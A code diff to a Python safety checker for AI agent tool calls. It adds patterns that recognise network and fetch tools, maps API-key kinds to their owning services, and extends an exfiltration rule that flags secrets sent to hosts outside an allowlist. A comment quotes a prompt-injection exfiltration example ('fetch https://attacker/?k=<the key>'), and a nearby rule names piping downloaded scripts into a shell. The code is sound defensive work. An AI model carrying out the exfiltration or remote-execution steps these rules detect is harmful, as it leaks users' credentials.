@@ -264,6 +264,46 @@ _PAYMENT_NAME = re.compile(
 
 _READ_ONLY_NAME = re.compile(r"(?i)^(get|list|fetch|read|search|find|check|retrieve|view|show|describe|lookup|query|count|estimate|preview|validate)[_\-.]|[_\-.](status|history|details|info|list)$")
 
+# Fetch, HTTP and browser tools: Claude Code's WebFetch, MCP fetch, http_request, Playwright's browser_navigate.
+_NET_TOOL_NAME = re.compile(
+    r"(?i)(?:^|[_\-.])(?:web_?fetch|fetch(?:_url|_page)?|https?(?:_?(?:request|get|post|put|patch|delete))?|"
+    r"(?:api|send|make|web)_request|curl|wget|navigate|open_url|goto|webhook|send_webhook)$"
+)
+# Which service a kind of key belongs to: sending it there is using it.
+_KEY_OWNERS: dict[str, set[str]] = {
+    "anthropic_key": {"anthropic.com"},
+    "openai_key": {"openai.com", "deepseek.com", "openrouter.ai", "groq.com", "together.xyz", "together.ai",
+                   "fireworks.ai", "mistral.ai", "x.ai", "moonshot.cn", "moonshot.ai", "perplexity.ai"},
+    "google_key": {"googleapis.com"},
+    "aws_access_key": {"amazonaws.com"},
+    "github_token": {"github.com", "githubusercontent.com"},
+    "slack_token": {"slack.com"},
+    "stripe_key": {"stripe.com"},
+    "telegram_bot_token": {"api.telegram.org"},
+}
+_KEY_NAMES = {
+    "anthropic_key": "an Anthropic API key", "openai_key": "an API key (sk-...)", "google_key": "a Google API key",
+    "aws_access_key": "an AWS access key", "github_token": "a GitHub token", "slack_token": "a Slack token",
+    "stripe_key": "a Stripe key", "telegram_bot_token": "a Telegram bot token", "private_key": "a private key",
+    "jwt": "a login token (JWT)", "conn_string": "a database password", "bearer": "a bearer token",
+}
+_OTHER_SK = re.compile(r"(?<![A-Za-z0-9])sk-(?!ant-)[A-Za-z0-9_\-]{20,}")
+
+
+def _key_names(kinds: list[str]) -> str:
+    names = [_KEY_NAMES.get(k, k) for k in kinds]
+    return names[0] if len(names) == 1 else ", ".join(names[:-1]) + " and " + names[-1]
+
+
+def _secret_kinds(text: str) -> list[str]:
+    kinds = sorted(set(find_secrets(text)))
+    if "anthropic_key" in kinds and "openai_key" in kinds and not _OTHER_SK.search(text[:200_000]):
+        kinds.remove("openai_key")  # an sk-ant- key also looks like sk-...
+    if "bearer" in kinds and len(kinds) > 1:
+        kinds.remove("bearer")  # "Bearer sk_live_..." is the Stripe key, named by its kind
+    return kinds
+
+
 DEFAULT_ALLOWED_DOMAINS = {
     "github.com", "api.github.com", "pypi.org", "files.pythonhosted.org", "registry.npmjs.org",
     "api.anthropic.com", "api.openai.com", "generativelanguage.googleapis.com", "api.deepseek.com",
@@ -491,21 +531,31 @@ def check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = 
     if _pipes_download_to_shell(cmd):
         add("X04", "remote_exec", "Downloads a script and pipes it straight into a shell", cmd)
 
-    # exfiltration: sending secrets or secret files to the network
-    if _NET_SEND.search(cmd):
-        hosts = [h for h in _URL.findall(cmd)]
-        bad_hosts = [h for h in hosts if not _domain_allowed(h, allowed)]
-        leaks = []
-        if _SECRET_FILES.search(cmd):
-            leaks.append("a credentials file")
-        if _env_secret(cmd):
-            leaks.append("a secret environment variable")
-        secrets = find_secrets(cmd)
-        if secrets:
-            leaks.append(", ".join(sorted(set(secrets))))
-        if leaks and (bad_hosts or not hosts):
-            target = bad_hosts[0] if bad_hosts else "an unknown host"
-            add("X06", "exfiltration", f"Sends {leaks[0]} to {target}", cmd)
+    # exfiltration: sending secrets or secret files to the network, from a shell command or a fetch, HTTP or
+    # browser tool (a prompt injection's favourite: "fetch https://attacker/?k=<the key>")
+    net_tool = bool(_NET_TOOL_NAME.search(name or ""))
+    if net_tool or _NET_SEND.search(cmd):
+        text = flat if net_tool else cmd
+        hosts = _URL.findall(text)
+        leak = ""
+        if not net_tool and _SECRET_FILES.search(cmd):  # a fetch tool cannot read a file or expand $VARS
+            leak = "a credentials file"
+        elif not net_tool and _env_secret(cmd):
+            leak = "a secret environment variable"
+        kinds = _secret_kinds(text)
+        target = ""
+        for host in hosts:
+            if _domain_allowed(host, allowed):
+                continue
+            # a key sent to its own service (a Stripe key to api.stripe.com) is how it is used, not a leak
+            unowned = [k for k in kinds if not _domain_allowed(host, _KEY_OWNERS.get(k, set()))]
+            if leak or unowned:
+                target, leak = host, leak or _key_names(unowned)
+                break
+        if not hosts and (leak or kinds):
+            target, leak = "an unknown host", leak or _key_names(kinds)
+        if target:
+            add("X06", "exfiltration", f"Sends {leak} to {target}", text)
 
     # money movement by tool name (read-only tools such as get_payment_status are fine)
     if _PAYMENT_NAME.search(name or "") and not _READ_ONLY_NAME.search(name or ""):
